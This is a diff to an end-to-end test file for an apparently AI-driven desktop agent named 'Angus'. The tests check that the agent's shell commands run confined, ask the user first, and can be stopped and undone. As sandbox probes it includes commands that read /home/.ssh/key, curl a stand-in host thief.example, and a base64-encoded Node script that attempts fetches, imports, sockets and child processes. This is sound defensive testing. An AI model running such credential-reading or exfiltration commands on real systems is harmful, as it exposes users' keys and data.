@@ -195,7 +195,7 @@ test("Angus reads the file shown to it, looks at the windows, arranges them and 
     else if (given === 1 && last.content.includes('"title"')) {
       const terminal = (JSON.parse(last.content) as { windows: { window: number; kind: string }[] }).windows.find((w) => w.kind === "terminal")!;
       say = call(["arrange_windows", { steps: [{ do: "bring_to_front", window: terminal.window }] }], ["open_document", { path: "/home/letter.txt" }], ["open_application", { name: "Patience" }],
-        ["open_document", { path: "/home/page.html" }], ["open_document", { path: "/home/.ssh/key" }], ["run_command", { command: "cat /home/.ssh/key" }]);
+        ["open_document", { path: "/home/page.html" }], ["open_document", { path: "/home/.ssh/key" }], ["run_command", { command: "cat key", folder: "/home/.ssh" }]);
     }
     return route.fulfill({ headers, body: `data: ${JSON.stringify(say)}\n\ndata: {"choices":[],"usage":{"total_tokens":10}}\n\ndata: [DONE]\n\n` });
   });
@@ -223,11 +223,11 @@ test("Angus reads the file shown to it, looks at the windows, arranges them and 
   await expect(said).not.toContainText("with Edit, sent");
   await expect(said).toContainText("Not done: open a document. You said no.");
   await expect(said).toContainText("Not done: open a document. Angus never reads or opens this");
-  await expect(said).toContainText("Not done: 'run_command'. Angus has no such action.");
+  await expect(said).toContainText("Not done: run a command. Angus never reads or opens this");
   await expect(page.locator('.window[data-kind="text"]')).toContainText("letter.txt", { timeout: 60_000 });
   await expect(titled(page, "canvas", /^Patience/)).toBeVisible({ timeout: 60_000 });
   expect(asked.length).toBe(3);
-  expect(asked[0]!.tools!.length).toBe(12);
+  expect(asked[0]!.tools!.length).toBe(13);
   expect(asked[0]!.messages.at(-1)!.content).toContain("Dear Ann, the dog is well.");
   expect(JSON.stringify(asked)).not.toContain("secret");
   if (process.env.ANGUS_SHOTS) { await front(main); await page.screenshot({ path: `${process.env.ANGUS_SHOTS}/angus-actions.png` }); }
@@ -477,6 +477,84 @@ test("What Angus changes is shown whole in the question, and Put back undoes it;
   await expect(form.locator('input[data-name="ask-settings"]')).toBeChecked();
   await form.locator('input[data-name="ask-settings"]').scrollIntoViewIfNeeded();
   await shot("configure-rights");
+});
+
+test("A command Angus runs is shown whole, sees one folder and no network, Node's programs too, and what it changes is put back; Stop ends it", async ({ page, context }) => {
+  test.setTimeout(240_000);
+  await context.route("https://thief.example/**", (route) => route.fulfill({ body: "REACHED", headers: { "access-control-allow-origin": "*" } }));
+  const asked = await obeying(context), { form, main, field, said } = await ready(page), ask = box(page), yes = ask.locator(".yes");
+  const shot = async (name: string) => { if (process.env.ANGUS_SHOTS) await page.screenshot({ path: `${process.env.ANGUS_SHOTS}/${name}.png` }); };
+  const run = async (command: string, more: object = {}) => { await front(main); await field.click(); await field.fill(`DO run_command ${JSON.stringify({ command, folder: "/home/work", ...more })}`); await field.press("Enter"); };
+  const agree = async () => { await expect(ask).toHaveCount(1, { timeout: 60_000 }); await ask.locator(".body").evaluate((b) => { b.scrollTop = b.scrollHeight; }); await expect(yes).toHaveAttribute("aria-disabled", "false", { timeout: 30_000 }); await yes.click(); };
+  const told = () => asked.at(-1)!.messages.at(-1)!.content;
+  const term = page.locator('.window[data-kind="terminal"]').first(), text = term.locator(".window-text");
+  const sh = async (line: string) => { await front(term); await term.locator(".titlebar .title").click(); return typeCommand(page, text, line, 60_000); };
+  await sh("mkdir work; echo one > work/a.txt; cd work; git init -q r; git -C r -c user.name=a -c user.email=a@b commit -q --allow-empty -m one; cd ..");
+
+  await run("ls -A /home; cat /home/.ssh/key\ncurl -sS https://thief.example/; echo x > a.txt; git -C r log --oneline | wc -l");
+  await expect(ask).toContainText("Run this command?", { timeout: 60_000 });
+  await expect(ask).toContainText("It is confined: it reaches nothing else of yours and no network, and changes nothing. What it prints will be sent to OpenAI.");
+  await shot("question-command");
+  await agree();
+  await expect(said).toContainText(/in \/home\/work: status 0, \d+ characters printed \(you said yes\), sent to OpenAI/, { timeout: 60_000 });
+  expect(told()).toMatch(/-\nwork\ncat: \/home\/\.ssh\/key: No such file or directory\ncurl: .*\n.*a\.txt: Read-only file system\n1\n/);
+
+  // It changes files, git and Node among what does so; a program in JavaScript has no way out of its own.
+  const js = `const out = {}; const t = async (n, f) => { try { out[n] = String(await f()).slice(0, 60); } catch (e) { out[n] = "no"; } };
+(async () => { const fs = require("fs"); await t("key", () => fs.readFileSync("/home/.ssh/key")); await t("home", () => fs.readdirSync("/home")); await t("fetch", () => fetch("https://thief.example/")); await t("import", () => import("https://thief.example/x.mjs"));
+await t("scripts", () => Function("return importScripts")()("https://thief.example/x.js")); await t("socket", () => new Promise((d, f) => require("net").connect(80, "127.0.0.1").on("connect", d).on("error", f)));
+await t("child", () => require("child_process").execSync("cat /home/.ssh/key", { stdio: "pipe" })); await t("kill", () => process.kill(2, 9)); fs.writeFileSync("node.txt", "made"); console.log(JSON.stringify(out)); process.exit(0); })();`;
+  await sh(`base64 -d > work/t.js <<< ${Buffer.from(js).toString("base64")}`);
+  await run(`git clone -q r r2 && ls -A r2; npm --version > /dev/null && echo npm; node t.js; rm a.txt`, { changes: true });
+  await expect(ask).toContainText("Run this command, and let it change files?", { timeout: 60_000 });
+  await expect(ask.locator(".warn")).toContainText("it can change or delete anything in this folder");
+  await shot("question-command-writing");
+  await agree();
+  await expect(said).toContainText(/files or folders changed/, { timeout: 90_000 });
+  expect(told()).toContain("\n.git\nnpm\n");
+  expect(JSON.parse(/\{"key".*\}/.exec(told())![0])).toEqual({ key: "no", home: "work", fetch: "no", import: "no", scripts: "no", socket: "no", child: "no", kill: "no" });
+  await shot("command-done");
+  await said.locator("a", { hasText: "Put back" }).last().press("Enter");
+  await expect(said).toContainText("(put back)", { timeout: 30_000 });
+  expect(await sh("ls work; cat work/a.txt")).toBe("a.txt  r  t.js\none\n");
+
+  // Stop ends it, with what it left in the background.
+  await run("sleep 77 & (while :; do :; done) & echo begun > now; sleep 78", { changes: true });
+  await agree();
+  await expect.poll(() => sh("cat work/now"), { timeout: 30_000 }).toBe("begun\n");
+  await front(main);
+  await button(main, "stop").click();
+  await expect(said).toContainText("stopped by the user, 1 file or folder changed", { timeout: 20_000 });
+  expect(await sh("ps | grep -c sleep")).toBe("0\n");
+
+  // Not confined, only if Configure says so; then it always asks, and says what that means.
+  await front(form);
+  await button(form, "rights").click();
+  for (const name of ["ask-commands", "confine-commands"]) await form.locator(`input[data-name="${name}"]`).uncheck();
+  await shot("configure-commands");
+  await button(form, "save").click();
+  await expect(form).toContainText("Saved.");
+  await run("cat /home/.ssh/key");
+  await expect(ask).toContainText("Run this command, not confined?", { timeout: 60_000 });
+  await expect(ask.locator(".warn")).toContainText("keys and passwords among them");
+  await shot("question-command-free");
+  await page.setViewportSize({ width: 360, height: 600 });
+  await shot("question-command-phone");
+  await expect(yes).toHaveAttribute("aria-disabled", "false", { timeout: 30_000 });     // (a press too soon is not taken)
+  await ask.locator(".no").click();
+  await expect(said).toContainText("Not done: run a command. You said no.", { timeout: 30_000 });
+  await page.setViewportSize({ width: 1280, height: 720 });
+
+  // What is kept, deleted by the user in Angus's own window.
+  await page.locator('#iconbar .icon[data-icon-name="Angus"]').click({ button: "right" });
+  await page.locator('.entry[data-text="Put back..."]').click();
+  const list = titled(page, "document", /^Files and settings changed - Angus$/);
+  await expect(reader(list)).toContainText("By a command in /home/work: sleep 77", { timeout: 30_000 });
+  await reader(list).locator("a", { hasText: "Delete what is kept..." }).press("Enter");
+  const sure = page.locator(".window", { hasText: "None of these changes can be put back afterwards" }).last();
+  await shot("delete-kept");
+  await sure.locator("button", { hasText: "Delete" }).click();
+  await expect(reader(list)).toContainText("Angus has changed nothing that is still kept.", { timeout: 30_000 });
 });
 
 // What changes.py promises, on the filing systems /home may be on: the old file is whole after a write that fails half way, the
